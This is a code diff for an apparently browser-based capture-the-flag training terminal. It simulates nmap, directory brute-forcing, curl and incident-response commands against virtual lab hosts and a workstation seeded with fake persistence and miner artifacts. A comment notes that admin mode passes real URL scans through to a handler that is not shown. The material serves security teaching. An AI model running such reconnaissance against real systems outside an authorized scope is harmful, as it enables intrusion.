         printLine(`[✓ LAB VPN CONNECTED] Interface: ${labVpnState.iface} • Assigned Lab IP: ${labVpnState.assignedIp}/24 • Subnet: ${labVpnState.subnet} • DNS: ${labVpnState.gateway}`, 'ok');
         printLine('[🧪 12 VIRTUAL CYBER-RANGE LAB VMs UNLOCKED] Run "boxes", "scan lab-vpn-02", or open V-Display -> CyberRange Lab v1.0!', 'access');
         if (typeof syncCtfLeaderboardProfile === 'function' && isTerminalUserVerifiedForWof()) syncCtfLeaderboardProfile();
+        tryAutoVerifyLiveAction(cleaned);
         return true;
       }
       if (cmd === 'vpn-disconnect' || cmd === 'vpn-down') {
@@ -6040,6 +6261,7 @@
           printLine(`LAB IP     : ${labVpnState.assignedIp}/24  •  Gateway/DNS: ${labVpnState.gateway}`, 'ok');
           printLine(`ROUTED NET : ${labVpnState.subnet} (All 12 Cyber-Range Virtual Machines Reachable!)`, 'access');
           printLine(`ACTIVATED  : ${labVpnState.connectedAt || 'Active'} via ${labVpnState.source.toUpperCase()}`, 'dim');
+          tryAutoVerifyLiveAction(cleaned);
         } else {
           printLine('[LAB VPN // DISCONNECTED] Private Cyber-Range subnet 10.10.0.0/16 is currently unreachable.', 'warn');
           printLine('SETUP GUIDE: Run "vpn-guide", generate config via "vpn-gen", and connect via "vpn-connect wg0" (or inside V-Display -> VPN / WG App)!', 'access');
@@ -6057,24 +6279,34 @@
           const badge = !vpnOk ? '🔐 VPN REQ' : (rankOk ? '● ONLINE  ' : `🔒 R${b.reqRank}+    `);
           printLine(`  [${badge}] #${String(i + 1).padStart(2, '0')} ${b.id.padEnd(14)} (${b.ip.padEnd(12)}) • ${b.tier.padEnd(6)} • ${b.quests} — ${b.os}`, vpnOk && rankOk ? 'ok' : 'dim');
         });
-        printLine('EXPLORE: "vpn-guide" -> "vpn-connect wg0" -> "scan lab-vpn-02" (or launch V-Display -> CyberRange Lab v1.0!)', 'access');
+        printLine('EXPLORE: "vpn-guide" -> "vpn-connect wg0" -> "nmap 10.10.24.10" / "scan lab-vpn-02" / "dirb 10.10.14.11"', 'access');
         printLine('====================================================================', 'dim');
+        tryAutoVerifyLiveAction(cleaned);
         return true;
       }
-      if (cmd === 'scan' || cmd === 'enum' || cmd === 'recon-box') {
-        const targetRaw = String(restArgs || '').trim().toLowerCase().replace(/\.fs\.local$/, '');
-        // In Admin Cyberdeck mode, allow real URL scanning (`scan https://...`) to fall through to Admin handler!
-        if (terminalUnlocked && targetRaw && !targetRaw.startsWith('lab-') && !/^10\.10\./.test(targetRaw)) {
+      if (cmd === 'scan' || cmd === 'enum' || cmd === 'recon-box' || cmd === 'nmap') {
+        const cleanArgs = String(restArgs || '').trim().replace(/(?:^|\s)-[a-zA-Z0-9]+(?:\s+\d[\d,-]*)?/g, ' ').trim();
+        const targetRaw = cleanArgs.toLowerCase().replace(/^https?:\/\//, '').replace(/\/.*$/, '').replace(/\.fs\.local$/, '');
+        // In Admin Cyberdeck mode (outside Arena), allow real URL scanning (`scan https://...`) to fall through!
+        if (cmd === 'scan' && terminalUnlocked && !adminArenaMode && targetRaw && !targetRaw.startsWith('lab-') && !/^10\.10\./.test(targetRaw) && targetRaw !== '127.0.0.1' && targetRaw !== 'localhost') {
           return false;
         }
         if (!targetRaw) {
-          printLine('[USAGE] scan <lab-vault-01 | lab-vpn-02 | lab-api-03 | ... | lab-zero-12> (run "boxes" to list all 12 VMs)', 'warn');
+          printLine('[USAGE] nmap <10.10.14.11 | lab-vault-01 | ... | 127.0.0.1>  (run "boxes" to list all 12 authorized lab targets)', 'warn');
+          return true;
+        }
+        if (targetRaw === '127.0.0.1' || targetRaw === 'localhost' || targetRaw === 'workstation-01') {
+          playHudSfx('tty-exec');
+          printLine('Starting FS-Nmap 7.95 Authorized Lab Scan against workstation-01 (127.0.0.1)...', 'sys');
+          vlabState.sockets.filter((s) => s.state === 'LISTEN' || s.proto === 'udp').forEach((s) => {
+            printLine(`  OPEN  ${s.local.padEnd(18)} ${s.proto.toUpperCase().padEnd(4)} ${s.proc.padEnd(14)} — ${s.note}`, 'ok');
+          });
           return true;
         }
         const box = CTF_RANGE_BOXES.find((b) => b.id === targetRaw || b.ip === targetRaw || b.host === targetRaw || (targetRaw === 'lab-api-02' && b.id === 'lab-api-03') || (targetRaw === 'lab-cloud-03' && b.id === 'lab-cloud-05') || (targetRaw === 'lab-k8s-04' && b.id === 'lab-k8s-07') || (targetRaw === 'lab-soc-05' && b.id === 'lab-soc-10'));
         if (!box) {
           playHudSfx('tty-deny');
-          printLine(`[SANDBOX SCANNER] Unknown virtual target "${targetRaw}". Available Cyber-Range VMs: ${CTF_RANGE_BOXES.map((b) => b.id).join(', ')}`, 'warn');
+          printLine(`[AUTHORIZED LAB SCOPE] Target "${targetRaw}" is outside the 10.10.0.0/16 FS-OS Cyber-Range. Available VMs: ${CTF_RANGE_BOXES.map((b) => `${b.id} (${b.ip})`).join(', ')}`, 'warn');
           return true;
         }
         if (box.requiresVpn && !labVpnState.connected) {
@@ -6090,11 +6322,16 @@
         }
         playHudSfx('tty-exec');
         reportTerminalProbe(cleaned, 'CTF_SANDBOX_RECON');
-        printLine(`=== [VIRTUAL PORT & SERVICE ENUMERATION // ${box.host} (${box.ip}) via ${labVpnState.connected ? labVpnState.iface : 'direct-starter'}] ===`, 'ok');
+        printLine(`=== [FS-NMAP PORT & SERVICE ENUMERATION // ${box.host} (${box.ip}) via ${labVpnState.connected ? labVpnState.iface : 'direct-starter'}] ===`, 'ok');
         printLine(`OS FINGERPRINT : ${box.os} • Quest Track: ${box.quests}`, 'sys');
         box.ports.forEach((p) => printLine(`  OPEN  ${p}`, 'ok'));
         box.notes.forEach((n) => printLine(`  FINDING -> ${n}`, 'access'));
+        if (vlabState.isolatedHosts.has(box.id)) {
+          printLine('  STATUS  -> [✓ EDR NETWORK ISOLATED — Lateral & C2 Egress Severed]', 'ok');
+        }
+        printLine('NEXT: Try "dirb ' + box.ip + '", "curl -i http://' + box.ip + '/", or "tls-cert ' + box.host + '"!', 'dim');
         printLine('====================================================================', 'dim');
+        tryAutoVerifyLiveAction(cleaned);
         return true;
       }
       if (cmd === 'bounties' || cmd === 'bounty' || cmd === 'triage') {
@@ -6220,71 +6457,523 @@
       }
       if (cmd === 'tools' || cmd === 'toolkit') {
         playHudSfx('tty-exec');
-        printLine('BUILT-IN OFFLINE CYBERSECURITY TRAINING & CRYPTO/CODEC LAB (35+ TOOLS — NO EXTERNAL BROWSER NEEDED!):', 'ok');
-        printLine('  codec / decoder                        — Open Interactive Visual Crypto & Codec Workbench UI!', 'ok');
-        printLine('  autodecode <str>  | magic <str>        — Smart Multi-Layer Auto-Detector & Recursive Unwrapper', 'access');
-        printLine('  boxes | scan <box> | bounties [1-5]    — 5 Virtual Cyber-Range Machines & 50 Bug Bounty Cases', 'access');
-        printLine('  twist | sitrep | respond <A|B|C>       — Real-Time Training Storyline & Live Plot Twist Containment', 'warn');
-        printLine('  b64enc / b64dec   | b32enc / b32dec    — Base64 & Base32 RFC 4648 encoders/decoders', 'sys');
-        printLine('  b58enc / b58dec   | jwtdec <jwt>       — Base58 & JWT Header/Payload inspector', 'sys');
-        printLine('  hex2txt / txt2hex | bin2txt / txt2bin  — Hexadecimal & 8-bit Binary converters', 'sys');
-        printLine('  dec2txt / txt2dec | oct2txt            — Decimal & Octal ASCII converters', 'sys');
-        printLine('  urlencode/urldec  | htmlenc/htmldec    — URL %XX, HTML entities & Unicode ("unidec")', 'sys');
-        printLine('  rot13 / rot47     | caesar <n> <txt>   — ROT13, ROT47, Caesar & "caesar-brute <txt>" (all 25!)', 'sys');
-        printLine('  atbash / rev      | morse-enc/morse-dec— Atbash mirror, Reverse & International Morse Code', 'sys');
-        printLine('  vigenere-enc/dec <key> <txt>           — Vigenere polyalphabetic cipher encryptor/decryptor', 'sys');
-        printLine('  xor <0xKEY|KEY> <hex|txt>              — Single-byte AND Repeating-Key XOR encryptor/decryptor', 'ok');
-        printLine('  aes-enc / aes-dec <pass> <txt|FSGCM1>  — Real Web Crypto AES-256-GCM + PBKDF2 encryptor/decryptor', 'ok');
-        printLine('  hash <txt>        | hmac <key> <msg>   — SHA-256 + SHA-512 + SHA-1 + MD5 + HMAC-SHA256', 'ok');
-        printLine('  cidr <ip/mask>    | chmod <octal> | cvss <vec> — Subnet, SUID & CVSS v3.1 analyzers', 'sys');
-        printLine(`  quests | hop <1-${CTF_QUEST_CHAIN.length}|next> | flag <ans> | wof — Conquer all ${CTF_QUEST_CHAIN.length} quests!`, 'ok');
+        printLine('FS-OS 9-CATEGORY INTERACTIVE CYBER-RANGE & OFFLINE CODEC LAB (95+ CLI TOOLS):', 'ok');
+        printLine('  [WEB]         nmap | dirb <ip> | curl [-i] <url> | patch <svc> <fix> | bounties | cvss', 'access');
+        printLine('  [FORENSICS]   ls [-la] | cd | pwd | find | cat | grep | strings | ps aux | ss -tulnp | pcap <file>', 'access');
+        printLine('  [LIVE OPS]    chmod <mode> <file> | kill -9 <pid> | rm <file> | ufw deny from <ip> | isolate <vm>', 'ok');
+        printLine('  [OSINT]       dig <domain> | tls-cert <host> | whois-lab <ip> | git-log', 'sys');
+        printLine('  [REVERSING]   objdump <bin> | decompile <bin> | strings <file> | xxd <file>', 'sys');
+        printLine('  [PWN DEFENSE] checksec <bin> | gdb-lab <bin> | patch compiler hardened-elf', 'sys');
+        printLine('  [STEGO]       exiftool <file> | binwalk <file> | stego <lsb|zwc> <file>', 'sys');
+        printLine('  [MOBILE / HW] apk-inspect <apk> | plist-inspect <plist> | firmware-inspect <fw>', 'sys');
+        printLine('  [CRYPTO LAB]  codec | autodecode | b64dec/b32dec/b58dec/b85dec | hex2txt | bin2txt | dec2txt', 'ok');
+        printLine('                rot13/rot18/rot47 | caesar-brute | atbash | rev | vigenere-dec | xor | xor-brute', 'sys');
+        printLine('                rc4 | aes-enc/aes-dec | cisco7 | jwtdec | hash | hmac | hashid | dbparse | cidr', 'sys');
+        printLine(`  [ARENA OPS]   path | notes [add <txt>] | quests [cat|tier|live] | hop <1-${CTF_QUEST_CHAIN.length}|next> | twist | boxes | vpn-guide`, 'warn');
+        return true;
+      }
+      if (cmd === 'path' || cmd === 'learn' || cmd === 'roadmap') {
+        playHudSfx('tty-exec');
+        const sb = global.FS_VLAB_SANDBOX || {};
+        printLine('====================================================================', 'dim');
+        printLine('🧭 FS-OS CYBER-RANGE // RECOMMENDED BEGINNER PATH & 9 OFFICIAL CATEGORIES', 'ok');
+        printLine('  OFFICIAL CATEGORIES (100% Original Challenges & Flags — Zero Plagiarism):', 'access');
+        (sb.categories || []).forEach((c) => {
+          const cnt = CTF_QUEST_CHAIN.filter((q) => q.category === c.id).length;
+          const done = CTF_QUEST_CHAIN.filter((q) => q.category === c.id && ctfQuestState.solvedQuests.includes(q.id)).length;
+          printLine(`  • ${c.label.padEnd(20)} [${String(done).padStart(2)}/${String(cnt).padEnd(2)}] — ${c.desc}`, 'sys');
+        });
+        printLine('  RECOMMENDED BEGINNER PATH:', 'ok');
+        (sb.beginnerPath || []).forEach((step) => printLine(`  ${step}`, 'sys'));
+        printLine('  DIFFICULTY FEEL SCALE: Warmup -> Field Ready -> Tactical -> Challenging -> Hardcore -> Apex Boss', 'dim');
+        printLine('  START NOW: "quests easy" | "quests web" | "quests forensics" | "quests osint" | "quests live" | "notes"', 'access');
+        printLine('====================================================================', 'dim');
+        tryAutoVerifyLiveAction(cleaned);
+        return true;
+      }
+      if (cmd === 'notes' || cmd === 'note' || cmd === 'notebook') {
+        playHudSfx('tty-exec');
+        const sub = restArgs.trim();
+        if (/^add\s+/i.test(sub)) {
+          const entry = `[${new Date().toISOString().slice(11, 19)}] ${sub.replace(/^add\s+/i, '').trim()}`;
+          vlabState.notes.push(entry);
+          if (vlabState.notes.length > 60) vlabState.notes.shift();
+          try { if (global.localStorage) global.localStorage.setItem(VLAB_NOTES_KEY, JSON.stringify(vlabState.notes)); } catch (_e) { /* ignore */ }
+          printLine(`[📝 NOTE SAVED #${vlabState.notes.length}] ${entry}`, 'ok');
+          tryAutoVerifyLiveAction(cleaned);
+          return true;
+        }
+        if (sub.toLowerCase() === 'clear') {
+          vlabState.notes = [];
+          try { if (global.localStorage) global.localStorage.removeItem(VLAB_NOTES_KEY); } catch (_e) { /* ignore */ }
+          printLine('[📝 NOTEBOOK CLEARED] Fresh investigation log ready.', 'warn');
+          return true;
+        }
+        printLine(`=== [OPERATOR INVESTIGATION NOTEBOOK // ${vlabState.notes.length} Entries] ===`, 'ok');
+        if (!vlabState.notes.length) {
+          printLine('  (No notes yet. Record observations via: notes add <your finding>)', 'dim');
+        } else {
+          vlabState.notes.forEach((n, idx) => printLine(`  ${String(idx + 1).padStart(2, '0')}. ${n}`, 'sys'));
+        }
+        printLine('USAGE: "notes add <observation>" | "notes clear"', 'dim');
+        return true;
+      }
+      if (cmd === 'reset-lab') {
+        vlabState = createFreshVlabState();
+        playHudSfx('tty-exec');
+        printLine('[✓ VIRTUAL LAB RESET] Workstation filesystem, processes, firewall & configs restored to initial incident state.', 'ok');
+        return true;
+      }
+      if (cmd === 'pwd' && (!terminalUnlocked || adminArenaMode)) {
+        playHudSfx('tty-exec');
+        printLine(vlabState.cwd, 'ok');
+        return true;
+      }
+      if (cmd === 'cd' && (!terminalUnlocked || adminArenaMode)) {
+        const dest = restArgs.trim() || '/home/analyst';
+        const norm = normalizeVlabPath(dest);
+        if (!isVlabDir(norm)) {
+          playHudSfx('tty-deny');
+          printLine(`[CD] Directory not found: ${norm}  (Try: /home/analyst, /var/log, /etc, /opt/app, /tmp, /lab/evidence)`, 'warn');
+          return true;
+        }
+        vlabState.cwd = norm;
+        playHudSfx('tty-exec');
+        printLine(`[CWD] ${vlabState.cwd}`, 'ok');
         return true;
       }
       if ((cmd === 'ls' || cmd === 'dir' || cmd === 'll') && (!terminalUnlocked || adminArenaMode)) {
         playHudSfx('tty-exec');
         reportTerminalProbe(cleaned, 'CTF_SANDBOX_RECON');
-        printLine('SANDBOX ARTIFACTS (/labyrinth/evidence — Virtual CTF Quest Files):', 'ok');
-        Object.keys(CTF_SANDBOX_FILES).forEach((fn) => {
-          const lockedTag = (fn === 'auth_jwt.tok' && ctfQuestState.rank < 2) || (fn === 'apex_shard.enc' && ctfQuestState.rank < 3)
-            ? '  [ELEVATE RANK TO INSPECT]'
-            : '';
-          printLine(`  -r--r--r--  ctf  ${fn.padEnd(18)}${lockedTag}`, lockedTag ? 'warn' : 'sys');
-        });
-        printLine('Tip: Read any file with "cat <filename>", e.g. "cat briefing.txt" or "cat signal_01.hex".', 'dim');
-        return true;
-      }
-      if (cmd === 'cat' || cmd === 'inspect' || cmd === 'type' || cmd === 'strings') {
-        const fn = restArgs.replace(/^.*\//, '').trim().toLowerCase();
-        if (!fn) {
-          if (terminalUnlocked && !adminArenaMode) return false;
-          printLine('[USAGE] cat <filename> — run "ls" to list available CTF evidence files.', 'warn');
+        const targetDirArg = restArgs.replace(/(?:^|\s)-[a-zA-Z]+/g, ' ').trim();
+        if (!targetDirArg && vlabState.cwd === '/home/analyst' && !restArgs.includes('-')) {
+          printLine(`=== [WORKSTATION-01 // ${vlabState.cwd} + /lab/evidence] ===`, 'ok');
+          const home = listVlabDirectory('/home/analyst');
+          home.dirs.forEach((d) => printLine(`  drwxr-xr-x  analyst  ${d}/`, 'access'));
+          home.files.forEach((f) => printLine(`  ${formatOctalToSymbolic(f.entry.mode)}  ${f.entry.owner.padEnd(8)} ${f.name.padEnd(22)} (mode ${f.entry.mode})`, f.entry.mode === '0777' || f.name === '.env' && f.entry.mode === '0644' ? 'warn' : 'sys'));
+          printLine('--- KEY DIRECTORIES: /var/log  /etc  /opt/app  /tmp  /var/www/uploads  /lab/evidence ---', 'dim');
+          const ev = listVlabDirectory('/lab/evidence');
+          ev.files.forEach((f) => {
+            const lockedTag = (f.name === 'auth_jwt.tok' && ctfQuestState.rank < 2) || (f.name === 'apex_shard.enc' && ctfQuestState.rank < 3) ? ' [ELEVATE RANK]' : '';
+            printLine(`  ${formatOctalToSymbolic(f.entry.mode)}  ${f.entry.owner.padEnd(8)} /lab/evidence/${f.name}${lockedTag}`, lockedTag ? 'warn' : 'dim');
+          });
+          printLine('Tip: Explore anywhere with "ls -la ~/.ssh", "ls /var/log", "ls /etc/cron.d", "find /", or "cat <path>"!', 'dim');
           return true;
         }
-        if (!CTF_SANDBOX_FILES[fn]) {
-          return false;
+        const listing = listVlabDirectory(targetDirArg || vlabState.cwd);
+        if (!listing.dirs.length && !listing.files.length) {
+          const single = resolveVlabFile(targetDirArg);
+          if (single) {
+            printLine(`  ${formatOctalToSymbolic(single.entry.mode)}  ${single.entry.owner.padEnd(8)} ${single.path}  (mode ${single.entry.mode})`, 'ok');
+            return true;
+          }
+          printLine(`[LS] Path not found: ${targetDirArg}`, 'warn');
+          return true;
         }
-        if ((fn === 'auth_jwt.tok' && ctfQuestState.rank < 2) || (fn === 'apex_shard.enc' && ctfQuestState.rank < 3)) {
+        printLine(`=== [LISTING // ${listing.dir}] ===`, 'ok');
+        listing.dirs.forEach((d) => printLine(`  drwxr-xr-x  root     ${d}/`, 'access'));
+        listing.files.forEach((f) => printLine(`  ${formatOctalToSymbolic(f.entry.mode)}  ${f.entry.owner.padEnd(8)} ${f.name.padEnd(26)} (mode ${f.entry.mode})`, 'sys'));
+        return true;
+      }
+      if (cmd === 'find' && (!terminalUnlocked || adminArenaMode)) {
+        playHudSfx('tty-exec');
+        const tok = restArgs.trim().split(/\s+/);
+        const base = tok[0] && tok[0].startsWith('/') ? normalizeVlabPath(tok[0]) : '/';
+        const kw = (tok[0] && !tok[0].startsWith('/') ? tok[0] : (tok[1] || '')).toLowerCase().replace(/^-name$/i, '');
+        const matches = Object.keys(vlabState.files).filter((fp) => fp.startsWith(base === '/' ? '/' : `${base}/`) && (!kw || fp.toLowerCase().includes(kw))).sort();
+        printLine(`=== [FIND ${base} ${kw ? `matching "${kw}"` : ''} // ${matches.length} Virtual Files] ===`, 'ok');
+        matches.slice(0, 40).forEach((fp) => printLine(`  ${fp}  (${vlabState.files[fp].mode})`, 'sys'));
+        return true;
+      }
+      if (cmd === 'cat' || cmd === 'inspect' || cmd === 'type' || cmd === 'strings' || cmd === 'head' || cmd === 'tail' || cmd === 'file' || cmd === 'stat' || cmd === 'xxd') {
+        const cleanArg = restArgs.replace(/^(?:-n\s+\d+\s+|\-\d+\s+)/, '').trim();
+        if (!cleanArg) {
+          if (terminalUnlocked && !adminArenaMode) return false;
+          printLine(`[USAGE] ${cmd} <path|filename> — e.g. "cat /var/log/auth.log", "strings /tmp/.xmr_beacon", "ls /opt/app"`, 'warn');
+          return true;
+        }
+        const resolved = resolveVlabFile(cleanArg);
+        if (!resolved) {
+          if (terminalUnlocked && !adminArenaMode) return false;
           playHudSfx('tty-deny');
-          printLine(`[SEALED ARTIFACT] "${fn}" requires higher CTF Rank (Current: Rank ${ctfQuestState.rank}). Clear earlier quests ("quests") to unlock!`, 'warn');
+          printLine(`[${cmd.toUpperCase()}] Virtual file "${cleanArg}" not found. Try "find /" or "ls /var/log".`, 'warn');
+          return true;
+        }
+        const baseFn = resolved.path.split('/').pop().toLowerCase();
+        if ((baseFn === 'auth_jwt.tok' && ctfQuestState.rank < 2) || (baseFn === 'apex_shard.enc' && ctfQuestState.rank < 3)) {
+          playHudSfx('tty-deny');
+          printLine(`[SEALED ARTIFACT] "${baseFn}" requires higher CTF Rank (Current: Rank ${ctfQuestState.rank}). Clear earlier quests ("quests") to unlock!`, 'warn');
           return true;
         }
         playHudSfx('tty-exec');
         reportTerminalProbe(cleaned, 'CTF_ARTIFACT_READ');
-        printLine(`--- [${fn}] ---`, 'ok');
-        CTF_SANDBOX_FILES[fn].forEach((l) => printLine(l, 'sys'));
+        if (cmd === 'stat' || cmd === 'file') {
+          printLine(`File: ${resolved.path} | Mode: ${resolved.entry.mode} (${formatOctalToSymbolic(resolved.entry.mode)}) | Owner: ${resolved.entry.owner} | Lines: ${resolved.entry.lines.length}`, 'ok');
+          if (resolved.entry.lines[0]) printLine(`Header: ${resolved.entry.lines[0]}`, 'sys');
+          return true;
+        }
+        if (cmd === 'xxd') {
+          const sample = resolved.entry.lines.slice(0, 3).join('\n');
+          printLine(`--- [XXD HEX PREVIEW // ${resolved.path}] ---`, 'ok');
+          printLine(`ASCII : ${sample.slice(0, 140)}`, 'sys');
+          printLine(`HEX   : ${FS_CODEC.txt2hex(sample.slice(0, 48))}`, 'dim');
+          return true;
+        }
+        printLine(`--- [${resolved.path} • mode ${resolved.entry.mode}] ---`, 'ok');
+        const outLines = cmd === 'head' ? resolved.entry.lines.slice(0, 5) : (cmd === 'tail' ? resolved.entry.lines.slice(-5) : resolved.entry.lines);
+        outLines.forEach((l) => printLine(l, 'sys'));
         return true;
       }
       if (cmd === 'grep') {
-        const m = restArgs.match(/^(\S+)\s+(\S+)$/);
-        if (!m) { printLine('[USAGE] grep <keyword> <filename>', 'warn'); return true; }
-        const pat = m[1].toLowerCase();
-        const fn = m[2].replace(/^.*\//, '').toLowerCase();
-        const lines = CTF_SANDBOX_FILES[fn];
-        if (!lines) { printLine(`[GREP] Virtual file "${fn}" not found. Run "ls".`, 'warn'); return true; }
-        const hits = lines.filter((l) => l.toLowerCase().includes(pat));
+        const m = restArgs.replace(/^-i\s+/, '').match(/^(\S+)\s+(\S+)$/);
+        if (!m) { printLine('[USAGE] grep <keyword> <path|filename|*>  (e.g. "grep Failed /var/log/auth.log")', 'warn'); return true; }
+        const pat = m[1].replace(/^["']|["']$/g, '').toLowerCase();
+        const target = m[2];
         playHudSfx('tty-exec');
-        if (!hits.length) printLine(`[GREP] 0 matches for "${pat}" in ${fn}.`, 'dim');
-        else hits.forEach((h) => printLine(`${fn}: ${h}`, 'ok'));
+        if (target === '*' || target === '.') {
+          let totalHits = 0;
+          Object.entries(vlabState.files).forEach(([fp, entry]) => {
+            entry.lines.forEach((ln) => {
+              if (ln.toLowerCase().includes(pat) && totalHits < 25) {
+                printLine(`${fp}: ${ln}`, 'ok');
+                totalHits += 1;
+              }
+            });
+          });
+          if (!totalHits) printLine(`[GREP] 0 matches for "${pat}" across virtual filesystem.`, 'dim');
+          return true;
+        }
+        const resolved = resolveVlabFile(target);
+        if (!resolved) { printLine(`[GREP] Virtual file "${target}" not found. Try "find /".`, 'warn'); return true; }
+        const hits = resolved.entry.lines.filter((l) => l.toLowerCase().includes(pat));
+        if (!hits.length) printLine(`[GREP] 0 matches for "${pat}" in ${resolved.path}.`, 'dim');
+        else hits.forEach((h) => printLine(`${resolved.path}: ${h}`, 'ok'));
+        return true;
+      }
+      if (cmd === 'rm' && (!terminalUnlocked || adminArenaMode)) {
+        const targetArg = restArgs.replace(/(?:^|\s)-[rfiv]+/g, ' ').trim();
+        if (!targetArg) { printLine('[USAGE] rm <path>  (e.g. "rm /etc/cron.d/sys_health_sync")', 'warn'); return true; }
+        const resolved = resolveVlabFile(targetArg);
+        if (!resolved) { playHudSfx('tty-deny'); printLine(`[RM] No such file: ${targetArg}`, 'warn'); return true; }
+        if (resolved.path.startsWith('/lab/evidence/')) {
+          playHudSfx('tty-deny');
+          printLine(`[RM] Protected read-only forensic evidence: ${resolved.path}`, 'warn');
+          return true;
+        }
+        delete vlabState.files[resolved.path];
+        playHudSfx('tty-auth-ok');
+        printLine(`[✓ REMOVED] Eradicated ${resolved.path} from workstation-01 cleanly.`, 'ok');
+        tryAutoVerifyLiveAction(cleaned);
+        return true;
+      }
+      if (cmd === 'crontab' && (!terminalUnlocked || adminArenaMode)) {
+        playHudSfx('tty-exec');
+        const cronEntry = vlabState.files['/etc/cron.d/sys_health_sync'];
+        if (restArgs.includes('-r')) {
+          if (cronEntry) delete vlabState.files['/etc/cron.d/sys_health_sync'];
+          printLine('[✓ CRONTAB PURGED] Removed rogue persistence schedule!', 'ok');
+          tryAutoVerifyLiveAction('rm /etc/cron.d/sys_health_sync');
+          return true;
+        }
+        printLine('=== [ACTIVE CRON JOBS // /etc/cron.d/] ===', 'ok');
+        if (cronEntry) cronEntry.lines.forEach((l) => printLine(`  ${l}`, 'warn'));
+        else printLine('  (Clean — no malicious persistence cron entries remaining!)', 'ok');
+        return true;
+      }
+      if ((cmd === 'ps') && (!terminalUnlocked || adminArenaMode)) {
+        playHudSfx('tty-exec');
+        printLine('USER       PID  %CPU %MEM  COMMAND', 'access');
+        vlabState.procs.forEach((p) => {
+          printLine(`${p.user.padEnd(10)} ${String(p.pid).padStart(4)} ${p.cpu.padStart(5)} ${p.mem.padStart(4)}  ${p.cmd}`, p.rogue ? 'crit' : 'sys');
+        });
+        printLine('Tip: Terminate a malicious process live with "kill -9 <PID>"!', 'dim');
+        return true;
+      }
+      if (cmd === 'kill' && (!terminalUnlocked || adminArenaMode)) {
+        const pidText = restArgs.trim().replace(/^(?:-\d+|-[A-Za-z]+|-s\s+\S+)\s+/i, '');
+        const mPid = pidText.match(/\b(\d{1,6})\b/);
+        if (!mPid) { printLine('[USAGE] kill -9 <PID>  (Run "ps aux" to inspect active PIDs)', 'warn'); return true; }
+        const pidNum = Number(mPid[1]);
+        const idx = vlabState.procs.findIndex((p) => p.pid === pidNum);
+        if (idx < 0) { playHudSfx('tty-deny'); printLine(`[KILL] Process PID ${pidNum} not found (already terminated or invalid).`, 'warn'); return true; }
+        if (pidNum <= 1000) { playHudSfx('tty-deny'); printLine(`[KILL] Refused to terminate critical system service PID ${pidNum} (${vlabState.procs[idx].cmd}). Hunt rogue PIDs via "ps aux"!`, 'warn'); return true; }
+        const killed = vlabState.procs.splice(idx, 1)[0];
+        vlabState.sockets = vlabState.sockets.filter((s) => s.pid !== pidNum);
+        playHudSfx('tty-auth-ok');
+        printLine(`[✓ SIGKILL DELIVERED] Terminated PID ${pidNum} (${killed.cmd}) & closed associated network sockets!`, 'ok');
+        tryAutoVerifyLiveAction(cleaned);
+        return true;
+      }
+      if ((cmd === 'ss' || cmd === 'netstat') && (!terminalUnlocked || adminArenaMode)) {
+        playHudSfx('tty-exec');
+        printLine('PROTO  STATE   LOCAL/REMOTE                                PID    PROCESS — AUDIT NOTE', 'access');
+        vlabState.sockets.forEach((s) => {
+          const isBad = /ROGUE|REVERSE|EXPOSED|UNAUTH/i.test(s.note);
+          printLine(`${s.proto.padEnd(6)} ${s.state.padEnd(7)} ${s.local.padEnd(42)} ${String(s.pid).padEnd(6)} ${s.proc} — ${s.note}`, isBad ? 'warn' : 'ok');
+        });
+        return true;
+      }
+      if ((cmd === 'ufw' || cmd === 'nft' || cmd === 'iptables' || cmd === 'block-ip') && (!terminalUnlocked || adminArenaMode)) {
+        playHudSfx('tty-exec');
+        if (restArgs.toLowerCase().trim() === 'status') {
+          printLine('=== [WORKSTATION FIREWALL // UFW / NFTABLES STATUS] ===', 'ok');
+          printLine(`BLOCKED IPs (${vlabState.blockedIps.size}): ${[...vlabState.blockedIps].join(', ') || '(none yet — hunt auth.log and run "ufw deny from <ip>")'}`, 'sys');
+          printLine(`KILL-SWITCH     : ${vlabState.patched.has('vpn:killswitch') ? 'ACTIVE (default deny outgoing outside wg0)' : 'INACTIVE (run "patch vpn killswitch" or "ufw default deny outgoing")'}`, 'access');
+          return true;
+        }
+        const ipMatch = restArgs.match(/\b(\d{1,3}(?:\.\d{1,3}){3}(?:\/\d{1,2})?)\b/);
+        if (ipMatch) {
+          vlabState.blockedIps.add(ipMatch[1]);
+          playHudSfx('tty-auth-ok');
+          printLine(`[✓ FIREWALL RULE APPLIED] DROP all ingress/egress packets matching ${ipMatch[1]}!`, 'ok');
+          tryAutoVerifyLiveAction(cleaned);
+          return true;
+        }
+        if (/default\s+deny\s+outgoing/i.test(restArgs)) {
+          vlabState.patched.add('vpn:killswitch');
+          playHudSfx('tty-auth-ok');
+          printLine('[✓ VPN KILL-SWITCH ARMED] Default outbound policy set to DENY outside wg0!', 'ok');
+          tryAutoVerifyLiveAction(cleaned);
+          return true;
+        }
+        printLine('[USAGE] ufw status | ufw deny from <ip> | ufw default deny outgoing | nft drop <ip>', 'warn');
+        return true;
+      }
+      if (cmd === 'dirb' || cmd === 'gobuster' || cmd === 'ffuf') {
+        const hostClean = restArgs.replace(/(?:^|\s)-[a-zA-Z]+(?:\s+\S+)?/g, ' ').trim().replace(/^https?:\/\//i, '').replace(/[:/].*$/, '').toLowerCase();
+        const sb = global.FS_VLAB_SANDBOX || {};
+        const aliasMap = { 'lab-vault-01': '10.10.14.11', 'lab-api-03': '10.10.20.22', 'lab-api-02': '10.10.20.22', 'lab-cloud-05': '10.10.30.33', 'lab-waf-06': '10.10.35.60', 'lab-bounty-09': '10.10.50.90' };
+        const ipKey = aliasMap[hostClean.replace(/\.fs\.local$/, '')] || hostClean;
+        const dirs = (sb.httpDirs || {})[ipKey];
+        if (!dirs) {
+          printLine(`[DIRB] Available authorized web lab hosts: ${Object.keys(sb.httpDirs || {}).join(', ')} (e.g. "dirb 10.10.14.11" or "dirb 10.10.50.90")`, 'warn');
+          return true;
+        }
+        playHudSfx('tty-exec');
+        printLine(`=== [FS-DIRB WEB CONTENT DISCOVERY // http://${ipKey}/] ===`, 'ok');
+        dirs.forEach((d) => printLine(`  [+] FOUND  http://${ipKey}${d}`, 'access'));
+        printLine(`Tip: Inspect any discovered endpoint with "curl -i http://${ipKey}<path>"!`, 'dim');
+        return true;
+      }
+      if (cmd === 'curl') {
+        const urlMatch = restArgs.match(/https?:\/\/[^\s'"]+/i);
+        const rawUrl = urlMatch ? urlMatch[0] : '';
+        const isLabTarget = /10\.10\.|\.fs\.local|127\.0\.0\.1/i.test(rawUrl);
+        if (terminalUnlocked && !adminArenaMode && !isLabTarget) return false;
+        if (!rawUrl) {
